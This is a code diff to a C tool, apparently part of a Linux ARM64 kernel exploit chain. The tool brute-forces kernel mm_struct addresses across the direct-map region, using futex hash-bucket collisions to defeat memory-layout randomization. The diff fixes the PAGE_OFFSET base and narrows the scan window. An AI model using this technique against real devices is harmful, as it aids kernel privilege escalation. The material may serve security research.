@@ -1,7 +1,7 @@
-/* Extended mm solver: scans the FULL 39-bit linear region [PAGE_OFFSET,
- * PAGE_OFFSET + 256GB) on the 0x400 SLUB grid. This covers every possible
- * per-boot memstart_addr randomization (ARM64_MEMSTART_ALIGN = 1GB quantum,
- * up to ~244GB shift) with one pass. Constraint set = pile word + all
+/* Extended mm solver: scans the VA39 direct-map candidate range starting at
+ * PAGE_OFFSET. The old 0xffffff8000000000 base was the vmalloc/image region,
+ * not PAGE_OFFSET; results from that range do not test direct-map mm pointers.
+ * Constraint set = pile word + all
  * same-bucket colliders from futex_probe; the candidate mm must put every
  * address in the same 2048-entry futex bucket. */
 #include <stdio.h>
@@ -77,8 +77,8 @@ int main(int argc, char **argv) {
     for (int i = 0; i < n; i++) a[i + 1] = strtoull(argv[3 + i], 0, 16);
     uint32_t HS = argc > n + 3 ? (uint32_t)strtoul(argv[n + 3], 0, 0) : 2048;
 
-    const uint64_t PO = 0xffffff8000000000ULL;
-    const uint64_t WINDOW = 1ULL << 38;  /* full 256GB linear region */
+    const uint64_t PO = 0xffffffc000000000ULL;
+    const uint64_t WINDOW = 0x800000000ULL;  /* 32GB upper bound; runtime scan is MemTotal-clamped */
     const uint64_t STEP = 0x400;         /* mm_struct SLUB grid */
 
     uint64_t hits = 0;
@@ -107,3 +107,4 @@ int main(int argc, char **argv) {
             HS, n, minmatch, (unsigned long long)scanned, (unsigned long long)hits, best);
     return 0;
 }
+
